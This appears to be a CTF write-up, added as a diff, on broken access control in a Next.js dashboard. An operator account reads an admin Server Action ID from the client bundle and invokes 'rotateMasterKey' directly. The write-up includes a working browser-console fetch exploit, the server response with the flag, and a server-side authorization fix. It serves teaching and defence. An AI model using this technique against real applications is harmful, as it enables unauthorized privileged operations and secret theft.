@@ -1,0 +1,221 @@
+# Need To Know — CTF Writeup
+
+**Challenge:** Need To Know  
+**Points:** 250  
+**Author:** devjr  
+**Target:** `https://16.178.198.97:8445/`  
+**Flag:** `bypass{f1c7d2bb1aa2a930fc7bf031}`
+
+## TL;DR
+
+The dashboard hides its **Admin Tools** panel from users whose role is `operator`. That looks like an access restriction, but it is only a frontend condition.
+
+The browser still downloads the JavaScript containing the admin functionality. One of the functions calls a Next.js Server Action named `rotateMasterKey`. By finding that action's ID in the JavaScript bundle and invoking it directly with the browser's authenticated session, the server returns the newly rotated master key.
+
+The important lesson: hiding a button is not the same as protecting the operation on the server.
+
+---
+
+## 1. Sign in and inspect the dashboard
+
+Open the challenge URL and sign in using the demo account supplied by the challenge. The dashboard identifies the logged-in user as:
+
+- Username: `ops_demo`
+- Role: `operator`
+
+The page itself is deliberately simple. It shows three fleet statistics and a last-sync timestamp.
+
+The challenge description gives us the useful hint:
+
+> Somewhere in what your browser already downloaded is a function this dashboard would rather you not call yourself.
+
+That points away from visual inspection and toward the JavaScript files loaded by the page.
+
+## 2. Find the dashboard JavaScript bundle
+
+The post-login HTML includes this script:
+
+```text
+/_next/static/chunks/app/dashboard/page-072a1462d7823250.js
+```
+
+This is a Next.js application, so the browser downloads the page's client-side JavaScript from the `/_next/static/chunks/` directory.
+
+You can open the bundle directly while logged in:
+
+```text
+https://16.178.198.97:8445/_next/static/chunks/app/dashboard/page-072a1462d7823250.js
+```
+
+Or fetch it from the browser console:
+
+```javascript
+const response = await fetch(
+  "/_next/static/chunks/app/dashboard/page-072a1462d7823250.js"
+);
+
+const source = await response.text();
+console.log(source);
+```
+
+Search the source for terms such as:
+
+```text
+Admin Tools
+rotateMasterKey
+maintenanceQueue
+```
+
+The minified bundle is not particularly readable, but these names are enough to locate the relevant code.
+
+## 3. Understand what the frontend is hiding
+
+The dashboard bundle contains an `Admin Tools` component. It has two buttons:
+
+- **Rotate Telematics Master Key**
+- **View Maintenance Queue**
+
+The first button calls a function named `rotateMasterKey`. The second calls `maintenanceQueue`.
+
+The important part is that the dashboard only renders this component when the user's role is `admin`. In the minified source, the condition looks like:
+
+```javascript
+"admin" === c && (0, n.jsx)(d, {})
+```
+
+Our account has the `operator` role, so the buttons are not displayed.
+
+However, the component and its functions are still present in the JavaScript bundle downloaded by the browser. The UI condition only decides whether to display the component. It does not, by itself, prove that the server checks the user's role when an action is called.
+
+## 4. Find the Server Action ID
+
+Near the beginning of the dashboard bundle, the `rotateMasterKey` function is registered through Next.js's server-reference helper.
+
+The relevant ID is:
+
+```text
+607f7769e56d192f55e330682d03024a29b94c9d
+```
+
+The minified code associates that ID with a callable server reference. The Admin Tools component later calls that reference when the key-rotation button is pressed.
+
+This is a Next.js Server Action. It is not an ordinary URL endpoint: the client tells Next.js which server action to execute using the `Next-Action` request header.
+
+## 5. Invoke the action directly
+
+Since the browser is already authenticated, we can make the request from the DevTools Console. This keeps the existing session cookies and sends the same kind of request the Next.js client would use.
+
+**Note:** The action is called `rotateMasterKey`, so it changes server-side state. On the challenge instance, invoke it once and save the response.
+
+Paste this into the console:
+
+```javascript
+(async () => {
+  const actionId =
+    "607f7769e56d192f55e330682d03024a29b94c9d";
+
+  const response = await fetch(location.href, {
+    method: "POST",
+    credentials: "same-origin",
+    headers: {
+      "Accept": "text/x-component",
+      "Next-Action": actionId
+    },
+    body: "[]"
+  });
+
+  const result = await response.text();
+
+  console.log("HTTP:", response.status);
+  console.log("Response:", result);
+
+  const match = result.match(/"masterKey":"([^"]+)"/);
+
+  if (match) {
+    console.log("Flag:", match[1]);
+  } else {
+    console.log("No masterKey field found in the response.");
+  }
+})();
+```
+
+The request uses:
+
+- `POST` — Next.js Server Actions are invoked through a POST request.
+- `credentials: "same-origin"` — sends the authenticated session cookies.
+- `Next-Action` — identifies the server action to execute.
+- `body: "[]"` — supplies an empty argument list because this action takes no arguments.
+- `Accept: "text/x-component"` — requests the React Server Components response format used by Next.js.
+
+## 6. Read the response
+
+The server returned HTTP `200` and a response containing:
+
+```text
+0:["$@1",["oOye6vrSvmZnBhtMnkuWB",null]]
+1:{"status":"rotated","masterKey":"bypass{f1c7d2bb1aa2a930fc7bf031}"}
+```
+
+The `masterKey` value is the flag.
+
+## 7. Final flag
+
+```text
+bypass{f1c7d2bb1aa2a930fc7bf031}
+```
+
+The platform accepted this value.
+
+---
+
+## Why this worked
+
+The issue is a classic **broken access control** problem.
+
+The frontend checked the user's role before rendering the Admin Tools component:
+
+```javascript
+role === "admin"
+```
+
+But the server action itself was callable by the authenticated `operator` account. The action ID was available in the JavaScript bundle, and the server did not enforce the same authorization restriction when processing the request.
+
+In other words:
+
+1. The browser downloaded the admin-related JavaScript.
+2. The UI hid the admin controls from the operator.
+3. The server action remained directly callable.
+4. The server performed the key rotation and returned the master key.
+
+A hidden button is not an authorization boundary. Sensitive operations must independently check the authenticated user's permissions on the server.
+
+## Reproducing the solve
+
+You only need:
+
+- A browser with DevTools.
+- Access to the challenge instance.
+- The demo account supplied by the challenge.
+- The Server Action ID shown above.
+
+No external tools, brute force, or password guessing were required. The entire solve can be reproduced from the browser.
+
+## Defensive takeaway
+
+A production application should enforce authorization inside every sensitive Server Action. For example, the server-side `rotateMasterKey` implementation should verify the current user's role before rotating anything:
+
+```javascript
+"use server";
+
+export async function rotateMasterKey() {
+  const user = await getCurrentUser();
+
+  if (!user || user.role !== "admin") {
+    throw new Error("Forbidden");
+  }
+
+  // Perform the rotation only after authorization.
+}
+```
+
+The exact authentication helper depends on the application, but the principle is the same: **never rely on frontend visibility checks to protect privileged server-side functionality.**
